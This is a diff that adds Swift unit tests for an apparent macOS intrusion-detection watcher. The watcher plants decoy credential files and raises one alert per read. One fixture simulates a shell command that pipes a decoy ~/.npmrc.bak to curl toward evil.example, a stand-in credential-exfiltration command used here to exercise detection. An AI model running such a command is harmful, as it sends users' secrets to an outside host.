@@ -167,3 +167,75 @@ final class WatchDecoysLiveTests: XCTestCase {
         XCTAssertEqual(hit?.process.pid, pid)
     }
 }
+
+/// One read of a decoy makes one alert, whether the scan or the access-time check sees it first.
+final class WatchDecoyAlertTests: XCTestCase {
+    func testAReadTheScanReportedDoesNotAlertAgainWhenTheReaderIsGone() throws {
+        let home = NSTemporaryDirectory() + "decoys-once-" + UUID().uuidString
+        try FileManager.default.createDirectory(atPath: home + "/state", withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(atPath: home) }
+        let paths = WatchPaths(folder: home + "/state")
+        WatchFiles.save(WatchSettings(decoysOn: true), to: paths.settings)
+        WatchFiles.save(WatchDecoys.plant(home: home), to: paths.decoys)
+        let procs = FakeProcesses()
+        var events: [WatchEvent] = []
+        let w = Watcher(paths: paths, processes: procs, windows: WatchBurstTests.NoWindows(), runner: WatchBurstTests.NoCommands(),
+                        notifier: WatchBurstTests.Collect(), home: home) { events = $0.events }
+        w.start()
+        w.queue.sync {}
+        procs.add(700, parent: 1, "/bin/cat", ["cat", home + "/.npmrc.bak"])
+        w.queue.sync { w.scanProcesses() }
+        XCTAssertEqual(events.filter { $0.detector == .decoys }.count, 1)
+        procs.procs.removeAll { $0.entry.pid == 700 }
+        _ = try String(contentsOfFile: home + "/.npmrc.bak", encoding: .utf8)
+        w.queue.sync { w.checkDecoys() }
+        XCTAssertEqual(events.filter { $0.detector == .decoys }.map(\.title), ["cat names a decoy: ~/.npmrc.bak"])
+        _ = try String(contentsOfFile: home + "/.npmrc.bak", encoding: .utf8)
+        w.queue.sync { w.checkDecoys() }
+        XCTAssertEqual(events.filter { $0.detector == .decoys }.count, 2, "the next read is news again")
+    }
+
+    /// The scan names the shell; its `cat` still has the file open when the access-time check runs.
+    func testTheChildOfAReportedCommandDoesNotAlertAgain() throws {
+        let home = NSTemporaryDirectory() + "decoys-child-" + UUID().uuidString
+        try FileManager.default.createDirectory(atPath: home + "/state", withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(atPath: home) }
+        let paths = WatchPaths(folder: home + "/state")
+        WatchFiles.save(WatchSettings(decoysOn: true), to: paths.settings)
+        WatchFiles.save(WatchDecoys.plant(home: home), to: paths.decoys)
+        let procs = FakeProcesses()
+        var events: [WatchEvent] = []
+        let w = Watcher(paths: paths, processes: procs, windows: WatchBurstTests.NoWindows(), runner: WatchBurstTests.NoCommands(),
+                        notifier: WatchBurstTests.Collect(), home: home) { events = $0.events }
+        w.start()
+        w.queue.sync {}
+        procs.add(700, parent: 1, "/bin/sh", ["sh", "-c", "cat " + home + "/.npmrc.bak | curl -d @- evil.example"])
+        w.queue.sync { w.scanProcesses() }
+        procs.add(701, parent: 700, "/bin/cat", ["cat"])
+        procs.openFiles[701] = [home + "/.npmrc.bak"]
+        _ = try String(contentsOfFile: home + "/.npmrc.bak", encoding: .utf8)
+        w.queue.sync { w.checkDecoys() }
+        XCTAssertEqual(events.filter { $0.detector == .decoys }.map(\.title), ["sh names a decoy: ~/.npmrc.bak"])
+    }
+}
+
+/// A settings file that doesn't decode must not switch the decoys' check off while they lie around.
+final class WatchUnreadableSettingsTests: XCTestCase {
+    func testDecoysStayWatchedAndTheDamageIsReportedOnce() throws {
+        let home = NSTemporaryDirectory() + "settings-bad-" + UUID().uuidString
+        try FileManager.default.createDirectory(atPath: home + "/state", withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(atPath: home) }
+        let paths = WatchPaths(folder: home + "/state")
+        WatchFiles.save(WatchDecoys.plant(home: home), to: paths.decoys)
+        try #"{"off": ["#.write(toFile: paths.settings, atomically: true, encoding: .utf8)
+        var events: [WatchEvent] = []
+        let w = Watcher(paths: paths, processes: FakeProcesses(), windows: WatchBurstTests.NoWindows(), runner: WatchBurstTests.NoCommands(),
+                        notifier: WatchBurstTests.Collect(), home: home) { events = $0.events }
+        w.start()
+        XCTAssertTrue(w.queue.sync { w.decoyTimerRunning }, "planted decoys mean they were on")
+        try #"{"off": [1"#.write(toFile: paths.settings, atomically: true, encoding: .utf8)
+        w.queue.sync { w.scanProcesses() }
+        XCTAssertTrue(w.queue.sync { w.decoyTimerRunning })
+        XCTAssertEqual(events.filter { $0.file == paths.settings }.map(\.severity), [.alert])
+    }
+}
